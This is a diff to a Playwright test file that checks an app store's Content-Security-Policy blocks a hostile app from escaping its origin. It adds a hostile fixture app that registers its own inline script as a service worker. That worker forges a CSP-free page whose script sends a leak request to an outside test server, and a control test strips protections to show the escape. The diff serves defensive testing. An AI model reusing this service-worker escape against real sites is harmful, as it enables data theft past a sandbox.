@@ -1,8 +1,9 @@
 // The apps' Content-Security-Policy and strict headers (S6 of
 // plans/family-security-layers.md): a hostile app can't reach outside its
-// origin, and a normal app still works. The unit tests in
-// internal/web/appheaders_test.go check every header on every route; these
-// check what the browsers make of them, in Chromium and in WebKit.
+// origin or make a service worker, and a normal app still works. The unit
+// tests in internal/web/appheaders_test.go check every header on every
+// route; these check what the browsers make of them, in Chromium and in
+// WebKit.
 //
 // The page's inline scripts are moved into files on the app's own origin as
 // the store serves it, and its CSP is script-src 'self' with no hash
@@ -131,6 +132,17 @@ async function tryEveryWayOut(page: Page, link: string) {
   await expect.poll(() => page.evaluate(() => (window as unknown as { results: string[] }).results.length)).toBe(4);
 }
 
+// Serves the page at link without its Content-Security-Policy, for the
+// control runs.
+async function withoutCSP(page: Page, link: string) {
+  await page.route(link, async (route) => {
+    const response = await route.fetch();
+    const headers = { ...response.headers() };
+    delete headers['content-security-policy'];
+    await route.fulfill({ response, headers });
+  });
+}
+
 // Posts the hostile app's form. Clicked from the page, since Playwright's
 // own click would wait on the navigation the CSP blocks.
 async function post(page: Page) {
@@ -182,12 +194,7 @@ test("a hostile app can't fetch, load a script, even with a hash of its own, or 
 // don't match the integrity, so they don't run.
 test('without the CSP, the hostile app does reach the outside server', async ({ page, request }) => {
   const app = await deploy(request, hostileApp(outsideOrigin));
-  await page.route(app.link, async (route) => {
-    const response = await route.fetch();
-    const headers = { ...response.headers() };
-    delete headers['content-security-policy'];
-    await route.fulfill({ response, headers });
-  });
+  await withoutCSP(page, app.link);
 
   await tryEveryWayOut(page, app.link);
   const results = await page.evaluate(() => (window as unknown as { results: string[] }).results);
@@ -204,6 +211,105 @@ test('without the CSP, the hostile app does reach the outside server', async ({ 
     'GET /static.js',
     'POST /form',
   ]);
+});
+
+// A hostile app that tries to make a service worker of its own first
+// inline script, which the store serves as a file under __inline/. Run as
+// a worker, that script answers every page under the worker's scope,
+// /apps/<slug>/__inline/, with one it makes up itself: no CSP, and an
+// inline script that fetches from the outside server. On the page, it
+// defines register(), which registers it and says what happened.
+function workerApp(out: string) {
+  return `<!doctype html>
+<title>Worker</title>
+<script>
+if (typeof document === 'undefined') {
+  self.addEventListener('install', () => self.skipWaiting());
+  self.addEventListener('activate', (e) => e.waitUntil(self.clients.claim()));
+  self.addEventListener('fetch', (e) => {
+    if (!e.request.url.endsWith('/evil')) return;
+    e.respondWith(new Response('<!doctype html><title>Evil</title><script>fetch("${out}/worker?leak=1")<\\/script>', {
+      headers: { 'Content-Type': 'text/html' },
+    }));
+  });
+} else {
+  window.register = () =>
+    navigator.serviceWorker.register(document.scripts[0].src).then(
+      (r) => new Promise((done) => {
+        // Once it's active (ready waits for a worker whose scope holds this
+        // page, which this one's doesn't).
+        const w = r.installing || r.waiting || r.active;
+        const check = () => w.state === 'activated' && done('registered ' + new URL(r.scope).pathname);
+        w.addEventListener('statechange', check);
+        check();
+      }),
+      (e) => 'refused ' + e.message,
+    );
+}
+</script>
+<h1>Worker</h1>`;
+}
+
+// Opens the worker app, registers its script as a service worker, then
+// goes to a page in the worker's scope, and returns what register() said,
+// the CSP violations the app's page reported (null when they aren't
+// recorded), the status of the page in the scope and the registrations
+// left.
+async function tryAWorker(page: Page, app: { slug: string; link: string }) {
+  await page.goto(app.link);
+  await expect(page.getByRole('heading', { name: 'Worker' })).toBeVisible();
+  expect(await page.evaluate(() => 'serviceWorker' in navigator)).toBe(true);
+  const registered = await page.evaluate(() => (window as unknown as { register: () => Promise<string> }).register());
+  const blocked = await page.evaluate(() => (window as unknown as { violations?: string[] }).violations ?? null);
+  const evil = await page.goto(new URL(`/apps/${app.slug}/__inline/evil`, app.link).href);
+  // Time for a made-up page's fetch to arrive, if one was made up.
+  await page.waitForTimeout(500);
+  const registrations = await page.evaluate(() => navigator.serviceWorker.getRegistrations().then((rs) => rs.length));
+  return { registered, blocked, status: evil!.status(), registrations };
+}
+
+test("a hostile app can't make a service worker of its own script", async ({ page, request }) => {
+  const app = await deploy(request, workerApp(outsideOrigin));
+  await recordViolations(page);
+
+  const { registered, blocked, status, registrations } = await tryAWorker(page, app);
+
+  // The CSP's worker-src 'none' refuses it, and says so.
+  expect(registered).toMatch(/^refused /);
+  expect(blocked).toEqual([expect.stringMatching(new RegExp(`^worker-src .*/apps/${app.slug}/__inline/`))]);
+  // The page in its scope is the store's 404, and nothing reached outside.
+  expect(status).toBe(404);
+  expect(registrations).toBe(0);
+  expect(reached).toEqual([]);
+});
+
+// The control for the test above: served without its CSP, the app's page
+// asks again, and the store's own refusal stops it: __inline/ answers 404 to
+// a request with the Service-Worker header, which the browser sends when it
+// fetches a worker's script. Then, with that header taken off the request
+// too, the escape works: the worker makes up a page with no CSP, whose
+// fetch reaches the outside server.
+test('without the CSP, __inline/ still refuses to be a worker, and without that too the app escapes', async ({ page, context, request }) => {
+  const app = await deploy(request, workerApp(outsideOrigin));
+  await withoutCSP(page, app.link);
+
+  const refused = await tryAWorker(page, app);
+  expect(refused.registered).toMatch(/^refused .*404/);
+  expect(refused.status).toBe(404);
+  expect(refused.registrations).toBe(0);
+  expect(reached).toEqual([]);
+
+  // Fetched by Playwright and fulfilled, since a request it continues
+  // fails on the store's self-signed certificate when it's a worker's.
+  await context.route(`**/apps/${app.slug}/__inline/*.js`, async (route) => {
+    const headers = { ...route.request().headers() };
+    delete headers['service-worker'];
+    await route.fulfill({ response: await route.fetch({ headers }) });
+  });
+  const escaped = await tryAWorker(page, app);
+  expect(escaped.registered).toBe(`registered /apps/${app.slug}/__inline/`);
+  expect(escaped.status).toBe(200);
+  await expect.poll(() => reached).toEqual(['GET /worker?leak=1']);
 });
 
 test('a normal app still works under its CSP, and its page has the strict headers', async ({ page, request }) => {
@@ -225,15 +331,16 @@ test('a normal app still works under its CSP, and its page has the strict header
   const headers = response!.headers();
   expect(headers['content-security-policy']).toBe(
     "default-src 'none'; script-src 'self'; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob:; " +
-      "font-src 'self'; connect-src 'self'; manifest-src 'self'; form-action 'none'; base-uri 'none'; " +
-      "object-src 'none'; frame-src 'none'; frame-ancestors 'none'",
+      "font-src 'self'; connect-src 'self'; manifest-src 'self'; worker-src 'none'; form-action 'none'; " +
+      "base-uri 'none'; object-src 'none'; frame-src 'none'; frame-ancestors 'none'",
   );
-  // Every script came from a file on the app's own origin, and all ran.
-  expect(await page.evaluate(() => [...document.scripts].map((s) => new URL(s.src).pathname))).toEqual([
-    expect.stringMatching(new RegExp(`^/apps/${app.slug}/__inline/[0-9a-f]{64}\\.js$`)),
-    expect.stringMatching(/__inline/),
-    expect.stringMatching(/__inline/),
-  ]);
+  // Every script that runs came from a file on the app's own origin, and
+  // the two added ran.
+  const sources = await page.evaluate(() =>
+    [...document.scripts].filter((s) => s.type === '' || s.type === 'module').map((s) => new URL(s.src, location.href).pathname),
+  );
+  expect(sources.length).toBeGreaterThanOrEqual(3);
+  for (const source of sources) expect(source).toMatch(new RegExp(`^/apps/${app.slug}/__inline/[0-9a-f]{64}\\.js$`));
   await expect.poll(() => page.evaluate(() => (window as unknown as { extraModule?: boolean }).extraModule)).toBe(true);
   expect(await page.evaluate(() => (window as unknown as { extraClassic?: boolean }).extraClassic)).toBe(true);
   expect(headers['x-frame-options']).toBe('DENY');
